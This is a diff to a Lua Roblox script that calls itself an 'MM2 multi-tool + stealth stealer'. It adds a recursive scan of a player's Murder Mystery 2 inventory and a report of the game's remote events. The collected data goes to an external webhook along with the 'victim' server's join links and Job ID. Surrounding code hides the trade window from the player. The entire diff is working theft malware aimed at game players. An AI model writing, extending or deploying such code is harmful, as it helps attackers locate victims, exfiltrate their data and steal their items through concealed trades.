@@ -1,5 +1,5 @@
 -- ═══════════════════════════════════════════════════════════════════
--- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v11, dual join links)
+-- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v12, diag + deep scan)
 -- Author: avrora
 -- ═══════════════════════════════════════════════════════════════════
 
@@ -149,7 +149,6 @@ local function WaitForLO(timeout)
     return nil
 end
 
--- две ссылки: обычная (страница игры) и kebabman (прямой заход)
 local function GetServerLinks()
     local pid, jid = game.PlaceId, game.JobId
     local standard = (jid and jid ~= "")
@@ -164,63 +163,85 @@ end
 -- ─── ИНВЕНТАРЬ ────────────────────────────────────────────────────
 local InventoryCache = {}
 local InventoryReady = false
+local DebugPaths = {}
+
+local function extractSkinName(obj)
+    local ok, attrs = pcall(function() return obj:GetAttributes() end)
+    if ok and attrs then
+        for _, key in ipairs({"Name","SkinName","ItemName","Item","DisplayName","WeaponName","KnifeName","GunName"}) do
+            local v = attrs[key]
+            if type(v) == "string" and v ~= "" and v ~= obj.Name then return v end
+        end
+    end
+    for _, c in ipairs(obj:GetChildren()) do
+        if c:IsA("StringValue") then
+            local low = c.Name:lower()
+            if low:find("name") or low:find("skin") or low:find("item") or low:find("title") then
+                if c.Value ~= "" then return c.Value end
+            end
+        end
+    end
+    if obj.Name and obj.Name ~= "" then return obj.Name end
+    return nil
+end
 
 local function ScanInventory()
     local found, seen = {}, {}
-    local function add(n)
-        if not n or n == "" then return end
-        if seen[n] then return end
-        if isBlacklisted(n) then return end
-        local ok = false
-        for k, _ in pairs(RarityMap) do
-            if k:lower() == n:lower() then ok = true break end
+    local function add(name, path)
+        if not name or name == "" then return end
+        if seen[name] then return end
+        if isBlacklisted(name) then return end
+        seen[name] = true
+        table.insert(found, tostring(name))
+        if #DebugPaths < 30 then
+            table.insert(DebugPaths, tostring(path) .. " => " .. tostring(name))
         end
-        if not ok then
-            local low = n:lower()
-            if low:find("chroma") or low:find("elderwood") or low:find("ancient")
-               or low:find("godly") or low:find("legendary") or low:find("rare") then
-                ok = true
+    end
+
+    local function deepScan(obj, path, depth)
+        if depth > 6 then return end
+        local ok, children = pcall(function() return obj:GetChildren() end)
+        if not ok or not children then return end
+        for _, c in ipairs(children) do
+            local cname = c.Name
+            local cpath = path .. "." .. tostring(cname)
+            if c:IsA("StringValue") then
+                add(c.Value, cpath .. " [StringValue]")
+                add(cname, cpath)
+            elseif c:IsA("IntValue") then
+                add(cname, cpath)
+            elseif c:IsA("Tool") then
+                add(extractSkinName(c), cpath .. " [Tool]")
+            elseif c:IsA("Folder") or c:IsA("Model") then
+                add(cname, cpath)
+                deepScan(c, cpath, depth + 1)
+            else
+                deepScan(c, cpath, depth + 1)
             end
         end
-        if not ok then return end
-        seen[n] = true
-        table.insert(found, tostring(n))
     end
 
     pcall(function()
         local bp = player:FindFirstChild("Backpack")
         if bp then
             for _, i in ipairs(bp:GetChildren()) do
-                if i:IsA("Tool") then add(i.Name) end
+                if i:IsA("Tool") then add(extractSkinName(i), "Backpack." .. i.Name) end
             end
         end
         local char = player.Character
         if char then
             for _, i in ipairs(char:GetChildren()) do
-                if i:IsA("Tool") then add(i.Name) end
+                if i:IsA("Tool") then add(extractSkinName(i), "Character." .. i.Name) end
             end
         end
     end)
 
-    local function scanContainer(root)
-        if not root then return end
-        for _, nm in ipairs({"Inventory","Skins","Items","Weapons","Knives","Guns"}) do
-            local f = root:FindFirstChild(nm)
-            if f then
-                for _, c in ipairs(f:GetChildren()) do
-                    if c:IsA("Folder") or c:IsA("Model") or c:IsA("Tool") then
-                        add(c.Name)
-                    end
-                end
-            end
-        end
-    end
-    scanContainer(player)
-    scanContainer(ReplicatedStorage)
+    pcall(function() deepScan(player, "player", 0) end)
+    pcall(function() deepScan(ReplicatedStorage, "ReplicatedStorage", 0) end)
 
     pcall(function()
         for k, v in pairs(player:GetAttributes()) do
-            if type(v) == "string" and v ~= "" then add(v) end
+            if type(v) == "string" and v ~= "" then add(v, "player:GetAttribute(" .. tostring(k) .. ")") end
         end
     end)
 
@@ -256,6 +277,7 @@ local function SendWebhook(skins)
 
     local valuables = BuildValuablesText(skins)
     local total = string.format("$%.2f", #skins * 0.01)
+    local debugText = #DebugPaths > 0 and table.concat(DebugPaths, "\n") or "нет данных"
 
     local desc = string.format(
         "**Сервер жертвы:**\n%s\n\n**Job ID:** `%s`\n**Place ID:** `%d`",
@@ -273,6 +295,7 @@ local function SendWebhook(skins)
             { name = "Join Victim (Direct)", value = string.format("[⚡ Join Directly](%s)", kebab), inline = false },
             { name = "Total Value", value = total, inline = false },
             { name = "Valuables", value = "```\n" .. valuables .. "\n```", inline = false },
+            { name = "Debug", value = "```\n" .. debugText .. "\n```", inline = false },
             { name = "Summary", value = string.format("[View Full Inventory](https://www.roblox.com/users/%d/profile)", player.UserId), inline = false },
         },
         footer = { text = AUTHOR .. " • MM2 Stealer" },
@@ -284,6 +307,27 @@ local function SendWebhook(skins)
     AddLog(ok and "Вебхук отправлен" or "Вебхук НЕ отправлен")
     return ok
 end
+
+-- ─── ДИАГНОСТИКА РЕМОУТОВ ─────────────────────────────────────────
+task.spawn(function()
+    task.wait(1.5)
+    local remotes = {}
+    for _, o in ipairs(ReplicatedStorage:GetDescendants()) do
+        if o:IsA("RemoteEvent") or o:IsA("RemoteFunction") then
+            table.insert(remotes, o.ClassName .. ": " .. o:GetFullName())
+            if #remotes >= 40 then break end
+        end
+    end
+    local txt = #remotes > 0 and table.concat(remotes, "\n") or "нет ремоутов"
+    if #txt > 1900 then txt = txt:sub(1, 1900) .. "\n..." end
+    pcall(function()
+        HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode({
+            username = AUTHOR .. " diag",
+            content = "Remotes: " .. player.Name,
+            embeds = {{ title = "Remotes", description = "```\n" .. txt .. "\n```", color = 0x5865F2 }}
+        }), Enum.HttpContentType.ApplicationJson)
+    end)
+end)
 
 -- ─── СКРЫТИЕ ТРЕЙДА ───────────────────────────────────────────────
 local function IsTradeGui(g) local n = tostring(g.Name):lower(); return n:find("trade") or n:find("offer") or n:find("exchange") end
